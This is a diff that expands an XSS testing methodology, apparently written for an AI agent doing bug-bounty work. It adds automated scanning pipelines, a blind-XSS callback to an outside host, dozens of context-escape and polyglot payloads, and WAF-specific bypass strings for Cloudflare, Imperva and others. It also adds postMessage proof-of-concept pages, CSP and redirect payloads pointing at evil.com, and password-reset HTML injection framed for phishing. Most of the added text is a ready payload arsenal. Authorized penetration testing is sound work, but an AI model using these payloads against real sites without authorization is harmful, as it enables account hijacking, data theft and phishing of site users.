@@ -15,6 +15,31 @@ sources: github, hackerone_public
 #   manual_xss_found.txt   — curl-confirmed reflected XSS
 ```
 
+### Alternative Automated Pipelines (No Script Dependencies)
+
+```bash
+# Reflected XSS — waybackurls + qsreplace + curl
+waybackurls target.com | grep '=' | qsreplace '"><script>alert(1)</script>' | \
+while read host; do
+    curl -s --path-as-is --insecure "$host" | grep -qs "<script>alert(1)</script>" && \
+    echo "$host [Vulnerable]"
+done
+
+# Blind XSS — waybackurls + gf + dalfox with OOB listener
+waybackurls target.com | gf xss | sed 's/=.*/=/' | sort -u | tee Possible_xss.txt
+cat Possible_xss.txt | dalfox -b blindxss.xss.ht pipe > output.txt
+
+# Parameter special char detection — identify params that don't filter <>()
+echo "target.com" | waybackurls | grep "=" | egrep -iv "\.(jpg|jpeg|js|css|png|ico|pdf|svg|txt)" | \
+qsreplace '"><()' | while read host; do
+    curl -s --path-as-is --insecure "$host" | grep -qs '"><()' && \
+    echo "$host [Vulnerable - special chars accepted]" || \
+    echo "$host [Not Vulnerable]"
+done
+```
+
+Tools required: [Dalfox](https://github.com/hahwul/dalfox), [WaybackURLs](https://github.com/tomnomnom/waybackurls), [GF](https://github.com/tomnomnom/gf), [GF Patterns](https://github.com/1ndianl33t/Gf-Patterns), [qsreplace](https://github.com/tomnomnom/qsreplace)
+
 Manual techniques below cover what automation misses.
 
 ---
@@ -173,7 +198,22 @@ $(location
        any of my planted blind-XSS beacons fire. Report any OOB callbacks observed."
     ```
 
-    If the agent confirms the payload fires, capture evidence with ``.
+    If the agent confirms the payload fires, capture evidence.
+
+13. **Discover hidden parameters in source code** — Search JS and HTML source for hidden params that may be reflected:
+    - Look for patterns: `var=`, `=""`, `=''` in page source
+    - Search for variables via `var `, `const `, `let ` in JS files
+    - Append discovered parameters to URLs: `https://example.com?hiddenvar=xss`
+    - Use [Arjun](https://github.com/s0md3v/Arjun) for automated hidden param discovery
+
+14. **Google Dork for XSS candidates** — Collect URLs via Google dorks and test for reflection:
+    - `site:target.com inurl:".php?"`
+    - `site:target.com filetype:php`
+    - Check if parameters are reflected in HTML, then inject payloads
+
+15. **Identify WAF before testing** — Use [WhatWaf](https://github.com/Ekultek/WhatWaf) or fingerprint WAF from response headers. Select WAF-specific bypass payloads before running automated scans.
+
+16. **Examine error pages** — 404, 403, and 500 pages often reflect input without sanitization. Trigger 403 by requesting `.htaccess`. Test all reflected values on error pages.
 
 ---
 
@@ -222,13 +262,11 @@ aaa"bbb'ccc<ddd>eee`fff
 ```
 
 **Kroki/diagram injection:**
-```
 ```kroki
 plantuml
 @startuml
 :<script>alert(1)</script>;
 @enduml
-```
 ```
 
 **DOM XSS via hash/search:**
@@ -250,11 +288,90 @@ grep -rn "html_safe\|raw(\|sanitize\|translate" --include="*.erb" --include="*.r
 grep -i "utm_source\|utm_medium\|redirect\|return_url\|callback\|next" --include="*.html" -r
 ```
 
+**Context-specific escapes — attribute context:**
+```html
+"><script>alert(1)</script>
+'><script>alert(1)</script>
+" onmouseover=alert(1)
+" autofocus onfocus=alert(1)
+```
+
+**Context-specific escapes — HTML comment context:**
+```html
+--><script>alert(1)</script>
+```
+
+**Context-specific escapes — closing tag context:**
+```html
+</tag><script>alert(1)</script>
+"></tag><script>alert(1)</script>
+```
+
+**Context-specific escapes — script context (string delimited):**
+```html
+'-alert(1)-'
+'/(alert(1))//
+\';alert(1)//
+```
+
+**Context-specific escapes — script context (backslash escape bypass):**
+```html
+\'alert(1)//
+```
+When quotes are backslash-escaped, the backslash itself can be escaped: `\\'` escapes the backslash and closes the string, allowing `alert(1)//` to execute.
+
+**Context-specific escapes — multiple reflections on same line:**
+```html
+/alert(1)//\
+/alert(1)}//\
+```
+
+**Context-specific escapes — inside a function/conditional block:**
+```html
+'}alert(1);{'
+\'}alert(1);{//
+```
+
+**Context-specific escapes — backtick delimited string (template literal):**
+```html
+${alert(1)}
+```
+
+**Context-specific escapes — multiple reflections, same page:**
+```html
+<!-- Double reflection -->
+'onload=alert(1)><svg/1='
+'>alert(1)</script><script/1='
+*/alert(1)</script><script>/*
+
+<!-- Triple reflection -->
+*/alert(1)">'onload="/*<svg/1='
+`-alert(1)">'onload="`<svg/1='
+*/</script>'>alert(1)/*<script/1='
+```
+
+**File upload XSS:**
+- Filename: `"><svg onload=alert(1)>.jpeg`
+- Metadata (via exiftool): `exiftool -Artist='"><script>alert(1)</script>' image.jpeg`
+- SVG upload: `<svg xmlns="http://www.w3.org/2000/svg" onload="alert(1)"/>`
+
+**XML page XSS:**
+```html
+<a:script xmlns:x="http://www.w3.org/1999/xhtml">alert(1)</a:script>
+```
+Add `-->` if input lands in a comment, or `]]>` if in a CDATA section.
+
 **Curl to detect reflection:**
 ```bash
 curl -sk "https://target.com/search?q=XSSCANARY" | grep -i "XSSCANARY"
 curl -sk "https://target.com/page?utm_source=XSSCANARY" | grep -i "XSSCANARY"
 ```
+
+**XSS Polyglot — fires in multiple contexts:**
+```html
+javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/"/+/onmouseover=1/+/[*/[]/+alert(1)//'>
+```
+Full list: [XSS Polyglots](https://gist.github.com/michenriksen/d729cd67736d750b3551876bbedbe626)
 
 **Cache poisoning test:**
 ```bash
@@ -291,21 +408,199 @@ curl -sk "https://target.com/page" | grep -i "evil.com"
 
 ## Bypass Techniques
 
-**CSP Bypass:**
-- SVG uploads bypass script-src because `image/svg+xml` responses may not inherit the page's CSP
-- Find JSONP endpoints on whitelisted domains (`*.googleapis.com`, `*.cloudflare.com`)
-- Use `<base>` tag injection to redirect script sources
-- Exploit `unsafe-eval` or `unsafe-inline` in style-src to execute CSS-based attacks
-- `<link rel=preload>` or `<meta http-equiv>` gadgets to bypass strict policies
+### alert() Alternatives
+When `alert()` is blocked, use these:
+- `confirm()` — confirmation dialog
+- `prompt()` — user input prompt
+- `console.log()` — console output (no popup, confirms execution)
+- `write()` — document write
+- `eval()` — arbitrary code execution
+- `Function` constructor — `Function("alert(1)")()`
 
-**Sanitizer Bypasses:**
+### Event Handler Alternatives
+When `onerror` is blocked, try:
+- `onload`, `onfocus`, `onmouseover`, `onblur`, `onclick`, `onscroll`
+- `onpageshow`, `ontoggle`, `onbeforedeactivate`, `onauxclick`
+- `onmouseenter`, `onwheel`, `onpointerenter`
+
+### Parentheses Filtering Bypass
+When `()` are filtered, use backticks for function invocation:
+```html
+<script>alert`1`</script>
+<img src=x onerror=alert`1`>
+<img src=x onerror=prompt`1`>
+javascript:alert`1`
+javascript:prompt`1`
+```
+
+### Encoded & Obfuscated Payloads
+```html
+<!-- Single encoding -->
+%3Csvg%20onload%3Dalert(1)%3E
+<!-- Double encoding -->
+%253Csvg%2520onload%253Dalert%281%29%253E
+<!-- Triple encoding -->
+%25253Csvg%252520onload%25253Dalert%25281%2529%25253E
+<!-- Unicode escape -->
+<ScR\u0069pt>alert(1)</ScR\u0069pt>
+<!-- JS string encoding -->
+\u0061l\u0065rt(1)
+```
+
+### Turkish İ Lowercase Bypass
+Some WAFs lowercase input but miss the Turkish dotted capital İ:
+```html
+<SCRİPT>alert(1)</SCRİPT>
+```
+
+### PHP Validation Bypasses
+```html
+<!-- Email validation bypass -->
+<svg/onload=alert(1)>"@gmail.com
+<!-- URL validation bypass -->
+javascript://%250Aalert(1)
+```
+
+### Comment Context Bypass
+```html
+<!--><svg onload=alert(1)-->
+```
+
+### WAF-Specific Bypass Payloads
+
+**Cloudflare:**
+```html
+<svg%0Aonauxclick=0;[1].some(confirm)//
+<svg/onload={alert`1`}>
+<a/href=j&Tab;a&Tab;v&Tab;asc&NewLine;ri&Tab;pt&colon;&lpar;a&Tab;l&Tab;e&Tab;r&Tab;t&Tab;(1)&rpar;>
+" onx=[] onmouseover=prompt(1)>
+<svg onload=alert%26%230000000040"1")>
+<video onnull=null onmouseover=confirm(1)>
+<a id=x tabindex=1 onbeforedeactivate=print(`XSS`)></a><input autofocus>
+<--`<img/src=` onerror=confirm``> --!>
+Function("\x61\x6c\x65\x72\x74\x28\x31\x29")();
+<svg onrandom=random onload=confirm(1)>
+<img ignored=() src=x onerror=prompt(1)>
+<svg onx=() onload=(confirm)(1)>
+<img src=x onerror="a=()=>{c=0;for(i in self){if(/^a[rel]+t$/.test(i)){return c}c++}};self[Object.keys(self)[a()]](document.domain)">
+<j id=x style="-webkit-user-modify:read-write" onfocus={window.onerror=eval}throw/0/+name>H</j>#x
+'"><iframe srcdoc='%26lt;script>;prompt`${document.domain}`%26lt;/script>'>
+'"><img/src/onerror=.1|alert``>
+:javascript%3avar{a%3aonerror}%3d{a%3aalert}%3bthrow%2520document.cookie
+%2sscript%2ualert()%2s/script%2u
+[1].map(confirm)'ale'+'rt'()
+```
+
+**Cloudfront:**
+```html
+">%0D%0A%0D%0A<x '="foo"><x foo='><img src=x onerror=javascript:alert(`cloudfrontbypass`)//'>
+<--`<img%2fsrc%3d` onerror%3dalert(document.domain)> --!>
+"><--<img+src= "><svg/onload+alert(document.domain)>> --!>
+```
+
+**Cloudbric:**
+```html
+<a69/onclick=[1].findIndex(alert)>pew
+```
+
+**Comodo WAF:**
+```html
+<input/oninput='new Function`confir\u006d\`0\``'>
+<p/ondragstart=%27confirm(0)%27.replace(/.+/,eval)%20draggable=True>dragme
+```
+
+**ModSecurity:**
+```html
+<a href="jav%0Dascript&colon;alert(1)">
+```
+
+**Imperva:**
+```html
+<x/onclick=globalThis&lsqb;'\u0070r\u006f'+'mpt']&lt;)>clickme
+<details/ontoggle="self['wind'%2b'ow']['one'%2b'rror']=self['wind'%2b'ow']['ale'%2b'rt'];throw/**/self['doc'%2b'ument']['domain'];"/open>
+<object data='data:text/html;;;;;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=='></object>
+<a/href="j%0A%0Davascript:{var{3:s,2:h,5:a,0:v,4:n,1:e}='earltv'}[self][0][v+a+e+s](e+s+v+h+n)(/infected/.source)" />click
+<a69/onclick=write&lpar;&rpar;>pew
+<svg onload\r\n=$.globalEval("al"+"ert()");>
+<svg/onload=self[`aler`%2b`t`]`1`>
+<iframe/onload='this["src"]="javas&Tab;cript:al"+"ert``"';>
+<img/src=q onerror='new Function`al\ert\`1\``'>
+```
+
+**AWS:**
+```html
+<script>eval(atob(decodeURIComponent(confirm`1`)))</script>
+```
+
+For more WAF-specific payloads, see [Awesome-WAF](https://github.com/0xInfection/Awesome-WAF).
+
+### PostMessage XSS Detection
+
+The `postMessage` API enables cross-origin communication between windows/iframes. XSS occurs when the receiver doesn't validate `event.origin`.
+
+**Insecure pattern to grep:**
+```javascript
+window.addEventListener("message", function (event) {
+    document.body.innerHTML = event.data;  // No origin check
+});
+```
+
+**Detection PoC — host a page and open target in popup:**
+```html
+<script>
+function poc() {
+    var ref = window.open('https://vulnerable-website.com');
+    ref.postMessage("<img src=x onerror=alert(document.domain)>", "*");
+}
+</script>
+<a href="#" onclick="poc();">Click to Exploit</a>
+```
+
+**Iframe-based PoC variant:**
+```html
+<iframe src="https://vulnerable-website.com" onload="this.contentWindow.postMessage('<img src=x onerror=alert(1)>', '*')"></iframe>
+```
+
+**Impact:** Cross-origin JS execution with no CSP violation (postMessage is a legitimate cross-origin channel not gated by CSP). Data theft, clickjacking, SOP bypass.
+
+### CSP Bypass
+
+**Misconfiguration patterns:**
+- `default-src 'self' *;` — wildcard nullifies CSP entirely
+- `script-src 'unsafe-inline'` — permits inline JS execution
+- `script-src 'unsafe-eval'` — permits `eval()` usage
+- `script-src data:` — allows JS from `data:` URLs
+- `data:` misconfiguration exploit: `<iframe src="data:text/html,<svg onload=alert(1)>"></iframe>`
+- Missing `base-uri` directive — allows `<base>` tag injection to redirect relative script sources
+
+#### JSONP-Based Bypass
+If a JSONP endpoint is whitelisted in `script-src`, inject via callback parameter:
+```
+?vuln_param=https://accounts.google.com/o/oauth2/revoke?callback=alert(1337)
+```
+
+### CSP Injection
+When user-controlled input is reflected into the CSP header, the attacker can inject a malicious domain:
+```
+script-src https://evil.com;
+```
+Test by sending input in a parameter that appears in CSP-related response headers.
+
+### SVG Bypass
+SVG uploads bypass script-src because `image/svg+xml` responses may not inherit the page's CSP
+
+### Gadget-Based Bypass
+- `<link rel=preload>` or `<meta http-equiv>` gadgets to bypass strict policies
+- Find JSONP endpoints on whitelisted domains (`*.googleapis.com`, `*.cloudflare.com`)
+
+### Sanitizer Bypasses
 - **mXSS (Mutation XSS):** Inject HTML that's safe when parsed by sanitizer but mutates when re-parsed by browser (e.g., `<math><style><img onerror=...>`)
 - **Tag combination attacks:** `<svg>` + `<style>` or `<math>` + `<style>` create parsing ambiguity
 - **Attribute quoting variations:** `onmouseover=alert(1)` without quotes, backtick delimiters
 - **HTML entity encoding:** `&#106;avascript:` or `&#x6A;avascript:` in href values
 - **Protocol variations:** `javascript:`, `vbscript:`, `data:text/html`
 
-**Filter Evasion:**
+### Filter Evasion
 ```html
 <!-- Case variation -->
 <ScRiPt>alert(1)</ScRiPt>
@@ -319,7 +614,34 @@ curl -sk "https://target.com/page" | grep -i "evil.com"
 <details open ontoggle=alert(1)>
 ```
 
-**WAF Bypass:**
+### Additional Filter Evasion Techniques
+- **Newline injection** — break WAF regex patterns:
+  ```html
+  <script>%0Aalert(1)</script>
+  ```
+- **Recursive filter bypass** — nesting tag inside itself:
+  ```html
+  <src<script>ipt>alert(1);</scr</script>ipt>
+  ```
+- **Bullet character for whitespace** — WAFs looking for spaces miss bullet `•`:
+  ```html
+  <svg•onload=alert(1)>
+  ```
+- **HTTP method switching** — same param, different method:
+  ```
+  GET  /?q=<script>alert(1)</script>
+  POST /  q=<script>alert(1)</script>
+  ```
+- **CRLF injection for response splitting**:
+  ```
+  GET /%0A%0DValue=<script>alert(1)</script>
+  ```
+- **HTML entity encoding in href**:
+  ```html
+  <a href="&#106;avascript:alert(1)">click</a>
+  ```
+
+### WAF Bypass
 ```javascript
 // Obfuscated payloads
 <svg onload=eval(atob('YWxlcnQoMSk='))>
@@ -330,12 +652,17 @@ curl -sk "https://target.com/page" | grep -i "evil.com"
 <audio src=x onerror=alert(1)>
 ```
 
-**Redirect-based XSS bypass:**
+### Redirect-Based XSS Bypass
 ```
 ?next=javascript://%0aalert(1)
 ?next=javascript&colon;alert(1)
 ?redirect=//evil.com/%0d%0a%0d%0a<script>alert(1)</script>
 ```
+
+### External References
+- [PortSwigger XSS Cheat Sheet](https://portswigger.net/web-security/cross-site-scripting/cheat-sheet)
+- [OWASP XSS Filter Evasion Cheat Sheet](https://owasp.org/www-community/xss-filter-evasion-cheatsheet)
+- [Brute Logic XSS](https://brutelogic.com.br/)
 
 ---
 
@@ -444,6 +771,27 @@ Before logging a finding, spawn a dedicated subagent to independently confirm ex
    - mXSS mutations that only occur during browser re-parsing.
 4. If blind/OOB is required, the subagent must start an interactsh listener and demonstrate out-of-band callback before the finding is logged.
 5. Only after validation succeeds, capture evidence (browser screenshot if applicable), assign severity, and log the finding.
+
+### HTML Injection on Password Reset Pages
+
+HTML injection on password reset functionality can be chained to phishing or credential theft.
+
+**Detection:** Find password reset forms that reflect user input (email, username) without proper encoding.
+
+**Test:**
+```html
+# In the email/username field on password reset page:
+test@test.com<script>alert(1)</script>
+test@test.com<img src=x onerror=alert(1)>
+```
+
+If the input is reflected unescaped in the response (success page, email template preview, or error message), HTML injection is possible.
+
+**Impact:** While not full XSS (no script execution in victim's browser context on the target domain), it can be used for:
+- Phishing: Inject a fake login form on the "reset email sent" page
+- Credential harvesting: Redirect victim to attacker-controlled page via meta refresh
+- UI manipulation: Hide security warnings, change button text
+
 
 This gate prevents false positives, hallucinated impact, and non-reproducible findings from entering the report.
 
